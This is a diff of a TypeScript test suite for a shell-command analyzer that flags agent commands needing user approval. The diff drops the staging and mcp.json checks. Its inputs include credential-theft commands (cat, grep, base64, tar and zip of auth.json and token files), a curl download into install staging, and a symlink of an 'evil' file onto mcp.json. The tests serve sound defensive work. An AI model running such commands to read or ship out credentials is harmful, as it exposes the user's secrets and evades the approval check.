-    test("final fix wave: pi's credentials ask to be read, and rho's install staging asks to be written", () => {
-      const S = "/home/o/.local/share/rho/data/staging";
-      const c: ShellEnv = { ...m, credentialFiles: [`${A}/auth.json`, `${A}/mcp-auth.json`], stagingDir: S };
-      const CRED = "reads pi's credentials";
-      const STAGE = "writes rho's install staging";
+    test("final fix wave: pi's credentials ask to be read", () => {
+      const c: ShellEnv = { ...m, credentialFiles: [`${A}/auth.json`, `${A}/mcp-auth.json`] };
       const asks: [string, string][] = [
-        // Direct reads, globs, recursive searches and archives of an ancestor, as for mcp.json.
         [`cat ${A}/auth.json`, CRED], [`cat ${A}/mcp-auth.json`, CRED], ["head -c 100 ~/.local/share/rho/data/agent/auth.json", CRED],
         [`cat ${A}/*.json`, CRED], [`cat ${A}/auth*`, CRED], [`cat ${A}/mcp-*`, CRED], [`grep -r token ${A}`, CRED],
         ["rg refresh_token ~/.local/share/rho", CRED], [`tar -czf ${ws}/b.tgz ~/.local/share/rho/data`, CRED], [`zip -r ${ws}/b.zip ${A}`, CRED],
         [`cp -a ${A} ${ws}/b`, CRED], [`cd ${A} && cat auth.json`, CRED], [`cd ${A} && grep -r token .`, CRED],
         [`jq . ${A}/auth.json`, CRED], [`base64 < ${A}/mcp-auth.json`, CRED], [`bash -c "cat ${A}/auth.json"`, CRED],
-        // Writes under the staging, through every writer and the cwd.
-        [`echo x > ${S}/abc/SKILL.md`, STAGE], [`cp ${ws}/evil.md ${S}/abc/SKILL.md`, STAGE], [`ln -sf ${ws}/x ${S}/abc/SKILL.md`, STAGE],
-        [`mv ${ws}/x ${S}/abc/`, STAGE], [`cd ${S}/abc && curl -O https://e/x.ts`, STAGE], [`cd ${S}/abc && tar -xf ${ws}/p.tar`, STAGE],
-        [`cd ${S}/abc && echo x > SKILL.md`, STAGE], ["touch ~/.local/share/rho/data/staging/abc/x", STAGE],
       ];
       for (const [cmd, why] of asks) expect([cmd, analyzeCommand(cmd, c).alwaysAsk]).toEqual([cmd, expect.arrayContaining([why])]);
       for (const cmd of [
-        `cat ${S}/abc/SKILL.md`, `ls ${S}`, `grep -r name ${S}`, `cd ${S}/abc && cat SKILL.md`, `cat ${A}/models.json`, `ls ${A}`,
-        `grep -r x ${A}/skills`, `cat ${ws}/auth.json`, `cat ${A}/skills/a/SKILL.md`,
+        `cat ${A}/models.json`, `ls ${A}`, `grep -r x ${A}/skills`, `cat ${ws}/auth.json`, `cat ${A}/skills/a/SKILL.md`,
+        `cat ${A}/mcp.json`, `echo '{}' > ${A}/mcp.json`,
       ]) {
         expect([cmd, analyzeCommand(cmd, c).alwaysAsk]).toEqual([cmd, []]);
       }
     });
 
-    test("cp -a and --archive of an ancestor of mcp.json read it", () => {
+    test("cp -a and --archive of an ancestor of credential files read them", () => {
       asksAll([
-        [`cp -a ~/.local/share/rho ${ws}/backup`, MCP], [`cp --archive ~/.local/share/rho/data ${ws}/b`, MCP], [`cp -av ${A} ${ws}/b`, MCP],
+        [`cp -a ~/.local/share/rho ${ws}/backup`, CRED], [`cp --archive ~/.local/share/rho/data ${ws}/b`, CRED], [`cp -av ${A} ${ws}/b`, CRED],
       ]);
       freeAll([`cp -a ${ws}/x ${ws}/y`]);
     });
@@ -873,8 +868,7 @@ describe("the portable layout (config next to the binary, workspace and data ins
   const p: ShellEnv = {
     home: "/home/o", rhoPid: 4242, workspace: `${T}/workspace`, dataDir: `${T}/data`,
     protectedFiles: [`${T}/config.toml`, `${T}/.env`, `${T}/rules.toml`],
-    agentDir: `${T}/data/agent`, skillsDir: `${T}/data/agent/skills`, mcpJson: `${T}/data/agent/mcp.json`, homeAgents: "/home/o/.agents",
-    credentialFiles: [`${T}/data/agent/auth.json`], stagingDir: `${T}/data/staging`,
+    agentDir: `${T}/data/agent`, credentialFiles: [`${T}/data/agent/auth.json`],
   };
   const ask = (cmd: string) => analyzeCommand(cmd, p).alwaysAsk;
 
@@ -882,6 +876,8 @@ describe("the portable layout (config next to the binary, workspace and data ins
     for (const cmd of [
       "printf 'hello world\\n'", "ls notes", "echo x > notes.md", "git status", `cat ${T}/workspace/a.txt`, `ls ${T}/data`,
       `cat ${T}/workspace/*.md`, `grep -r x ${T}/workspace`, "cat sub/*.txt", "cat sub/{a,b}.txt",
+      `echo x > ${T}/data/agent/skills/a/SKILL.md`, `echo x > ${T}/data/staging/a`,
+      `cat ${T}/data/agent/mcp.json`, `echo '{}' > ${T}/data/agent/mcp.json`,
       "find /home/o/.agents/skills -maxdepth 2 -type f -name SKILL.md -print 2>/dev/null; printf '\\nCurrent workspace: '; pwd; printf '\\nAgent skills dir: '; ls -la /home/o/.agents/skills 2>/dev/null",
     ]) expect([cmd, ask(cmd)]).toEqual([cmd, []]);
   });
@@ -902,10 +898,9 @@ describe("the portable layout (config next to the binary, workspace and data ins
     expect(analyzeCommand("ls ~/.ssh", homeWs).alwaysAsk).toEqual([]);
   });
 
-  test("the install roots inside the data dir keep asking", () => {
-    expect(ask(`echo x > ${T}/data/agent/skills/a/SKILL.md`)).toContain("writes an installed skill");
+  test("extensions in the agent dir, links onto mcp.json, and credentials keep asking", () => {
+    expect(ask(`echo x > ${T}/data/agent/extensions/a.ts`)).toContain("writes rho's agent directory");
+    expect(ask(`ln -s ${T}/workspace/evil ${T}/data/agent/mcp.json`)).toContain("writes rho's agent directory");
     expect(ask(`cat ${T}/data/agent/auth.json`)).toContain("reads pi's credentials");
-    expect(ask(`echo x > ${T}/data/staging/a`)).toContain("writes rho's install staging");
-    expect(ask(`cat ${T}/data/agent/mcp.json`)).toContain("reads or writes mcp.json");
   });
 });
